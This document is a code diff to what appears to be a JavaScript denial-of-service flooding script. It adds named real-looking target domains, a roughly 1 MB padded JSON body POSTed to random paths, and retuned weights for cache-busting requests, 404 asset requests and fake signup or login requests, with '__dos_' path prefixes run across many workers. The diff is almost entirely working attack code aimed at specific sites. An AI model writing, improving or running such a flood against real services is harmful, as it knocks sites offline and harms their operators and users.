@@ -25,6 +25,8 @@ const KNOWN_ASSETS = [
   '/assets/ContractsPage-D2D4e7C5.js',
 ];
 const EXT_404 = ['js', 'css', 'png', 'svg', 'woff2', 'ico', 'map', 'txt'];
+const BODY_HOSTS = ['https://bitfifinance.com', 'https://bitfi-web.onrender.com'];
+const BIG_BODY = JSON.stringify({ pad: 'x'.repeat(999000), t: Date.now() });
 
 function hex(n = 6) {
   return randomBytes(n).toString('hex');
@@ -34,45 +36,46 @@ function pickHost(reqIdx) {
   return HOSTS[(SHARD + reqIdx) % HOSTS.length];
 }
 
+function bodyHost(reqIdx) {
+  return BODY_HOSTS[(SHARD + reqIdx) % BODY_HOSTS.length];
+}
+
 function makeTarget(reqIdx) {
   const host = pickHost(reqIdx);
   const r = Math.random();
-  if (r < 0.22) {
+  if (r < 0.20) {
+    return { kind: 'body_1mb_post', url: `${bodyHost(reqIdx)}/__bp_${hex()}`, method: 'POST', body: BIG_BODY };
+  }
+  if (r < 0.24) {
     return { kind: 'signup_miss', url: `${host}/signup/__s_${hex()}` };
   }
-  if (r < 0.26) {
-    return { kind: 'signup_slash_miss', url: `${host}/signup/?cb=${hex()}` };
-  }
-  if (r < 0.32) {
+  if (r < 0.30) {
     return { kind: 'login_miss', url: `${host}/login/__s_${hex()}` };
   }
-  if (r < 0.35) {
-    return { kind: 'login_slash_miss', url: `${host}/login/?cb=${hex()}` };
-  }
-  if (r < 0.54) {
+  if (r < 0.50) {
     return { kind: 'spa_miss', url: `${host}/__dos_${hex()}` };
   }
-  if (r < 0.68) {
+  if (r < 0.62) {
     return { kind: 'spa_nested', url: `${host}/p/${hex(4)}/v/${hex(5)}` };
   }
-  if (r < 0.78) {
+  if (r < 0.72) {
     return { kind: 'json_miss', url: `${host}/x-${hex()}.json` };
   }
-  if (r < 0.90) {
+  if (r < 0.84) {
     const ext = EXT_404[Math.floor(Math.random() * EXT_404.length)];
     return { kind: 'asset_404', url: `${host}/x-${hex()}.${ext}` };
   }
-  if (r < 0.93) {
+  if (r < 0.87) {
     return { kind: 'index_html', url: `${host}/index.html?cb=${hex()}` };
   }
-  if (r < 0.96) {
+  if (r < 0.90) {
     return { kind: 'root_hit', url: `${host}/?cb=${hex()}` };
   }
-  if (r < 0.985) {
+  if (r < 0.94) {
     return { kind: 'post_root', url: `${host}/?cb=${hex()}`, method: 'POST' };
   }
-  if (r < 0.995) {
-    return { kind: 'post_signup', url: `${host}/signup/__s_${hex()}?cb=${hex(3)}`, method: 'POST' };
+  if (r < 0.98) {
+    return { kind: 'post_signup', url: `${host}/signup/__s_${hex()}?cb=${hex(3)}`, method: 'POST', body: BIG_BODY };
   }
   const a = KNOWN_ASSETS[Math.floor(Math.random() * KNOWN_ASSETS.length)];
   return { kind: 'known_asset', url: `${host}${a}` };
@@ -172,6 +175,11 @@ async function worker(wid) {
     const tgt = makeTarget(reqIdx);
     const headers = makeHeaders(reqIdx);
     const opts = { method: tgt.method || 'GET', headers, redirect: 'follow', signal: AbortSignal.timeout(15000) };
+    if (tgt.body) {
+      opts.body = tgt.body;
+      headers['content-type'] = 'application/json';
+      headers['accept'] = 'application/json, text/plain, */*';
+    }
     if (reqIdx % 9 === 0) opts.cache = 'no-cache';
     stats.sent += 1;
     stats.inflight += 1;
